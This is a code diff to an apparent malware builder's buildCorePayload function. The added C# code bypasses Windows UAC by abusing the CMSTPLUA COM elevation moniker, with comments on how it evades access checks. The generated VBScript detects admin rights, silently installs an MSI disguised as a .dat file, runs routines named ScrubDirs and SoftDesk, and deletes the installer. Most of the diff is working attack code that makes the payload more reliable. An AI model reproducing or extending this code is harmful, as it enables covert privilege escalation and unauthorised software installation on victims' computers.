@@ -79,13 +79,19 @@ function buildCorePayload() {
   const msiName = "\\ncdk.dat";
   const checkCmd = 'cmd /c net session > nul 2>&1';
   const psPath = '$env:SystemRoot\\System32\\WindowsPowerShell\\v1.0\\powershell.exe';
-const csharpCode = `
+// COM Elevation Moniker: CoGetObject("Elevation:Administrator!new:{CLSID}")
+  // returns an ELEVATED instance of CMSTPLUA. Plain CreateInstance/GetTypeFromCLSID
+  // is rejected with E_ACCESSDENIED for medium-integrity tokens because the COM
+  // class is ACL-protected; the moniker instantiates it in the elevated context.
+  const csharpCode = `
 using System;
 using System.Runtime.InteropServices;
 
 [ComImport,Guid("6EDD6D74-C007-4E75-B76A-E5740995E24C"), InterfaceType(ComInterfaceType.InterfaceIsIUnknown)]
-public interface ICMLuaUtil { [PreserveSig]int ShellExec([MarshalAs(UnmanagedType.LPWStr)] string exe, [MarshalAs(UnmanagedType.LPWStr)] string a, [MarshalAs(UnmanagedType.LPWStr)] string d, uint show, uint flags); }
-public class E { [STAThread] public static void Go(string s) { var t=Type.GetTypeFromCLSID(new Guid("3E5FC7F9-9A51-4367-9063-A120244FBEC7")); var o=Activator.CreateInstance(t); var util=(ICMLuaUtil)o; util.ShellExec("cmd.exe", "/c "+s, null, 0, 0); } }
+interface ICMLuaUtil{[PreserveSig]int M1();[PreserveSig]int M2();[PreserveSig]int M3();[PreserveSig]int M4();[PreserveSig]int M5();[PreserveSig]int M6();[PreserveSig]int ShellExec(string f,string a,string d,uint m,uint s);}
+[StructLayout(LayoutKind.Sequential)]
+struct B3{public uint cbStruct,grfFlags,grfMode,dwTickCountDeadline,dwTrackFlags,dwClassContext,locale;public IntPtr pServerInfo,hwnd;}
+public class E{[DllImport("ole32.dll",EntryPoint="CoGetObject",CharSet=CharSet.Unicode)]static extern int CoGetObject(string n,[In]ref B3 o,[MarshalAs(UnmanagedType.LPStruct)]Guid r,[MarshalAs(UnmanagedType.Interface)]out object v);public static void Go(string p){B3 o=new B3();o.cbStruct=(uint)Marshal.SizeOf(typeof(B3));o.dwClassContext=4;o.hwnd=IntPtr.Zero;object v;int h=CoGetObject("Elevation:Administrator!new:{3E5FC7F9-9A51-4367-9063-A120244FBEC7}",ref o,new Guid("6EDD6D74-C007-4E75-B76A-E5740995E24C"),out v);if(h>=0)((ICMLuaUtil)v).ShellExec("wscript.exe","//e:VBScript \\"" + p + "\\"",null,0,0);}}
 `.trim();
 
   // Base64 the C# so the PowerShell command contains no quote characters at all,
@@ -106,7 +112,31 @@ Set WshShell = CreateObject("WScript.Shell")
 Set Env = WshShell.Environment("PROCESS")
 Set Fso = CreateObject("Scripting.FileSystemObject")
 
-If WshShell.Run("${checkCmd}", 0, True) = 0 Or WScript.Arguments.Named.Exists("e") Then
+' Admin check. WshShell.Run with bWaitOnReturn can fail outright ("Unable to
+' wait for process") on some hosts, which would abort the script here, so the
+' call is guarded and a failure simply means "not elevated".
+Dim isElevated : isElevated = False
+Dim mkTest : mkTest = Env("TEMP") & "\\${randVar()}.flag"
+On Error Resume Next
+Dim ec : ec = WshShell.Run("${checkCmd}", 0, True)
+If Err.Number = 0 Then
+    If ec = 0 Then isElevated = True
+Else
+    Err.Clear
+End If
+WshShell.Run "cmd /c net session > nul 2>&1 && echo y > """ & mkTest & """", 0, False
+Dim tries : tries = 0
+Do While Not Fso.FileExists(mkTest) And tries < 30
+    WScript.Sleep 100
+    tries = tries + 1
+Loop
+If Fso.FileExists(mkTest) Then
+    isElevated = True
+    Fso.DeleteFile mkTest, True
+End If
+On Error GoTo 0
+
+If isElevated Or WScript.Arguments.Named.Exists("e") Then
     RunThrough
     WScript.Quit
 End If
@@ -136,14 +166,21 @@ Sub RunThrough
     End If
     On Error GoTo 0
     If Fso.FileExists(msi) And Fso.GetFile(msi).Size > 10000 Then
-        exitCode = WshShell.Run("msiexec /i " & q & msi & q & " /qn /norestart", 1, True)
-        If exitCode = 0 Then
+        Dim okFlag : okFlag = Env("TEMP") & "\\${randVar()}.inst"
+        On Error Resume Next
+        WshShell.Run "cmd /c msiexec /i " & q & msi & q & " /qn /norestart && echo y > " & q & okFlag & q, 1, False
+        Dim w : w = 0
+        Do While Not Fso.FileExists(okFlag) And w < 300
+            WScript.Sleep 200
+            w = w + 1
+        Loop
+        If Fso.FileExists(okFlag) Then
+            Fso.DeleteFile okFlag, True
             Call ScrubDirs
             Call SoftDesk
         End If
-        On Error Resume Next
-        Fso.DeleteFile msi
         On Error GoTo 0
+        Fso.DeleteFile msi
     End If
 End Sub
 
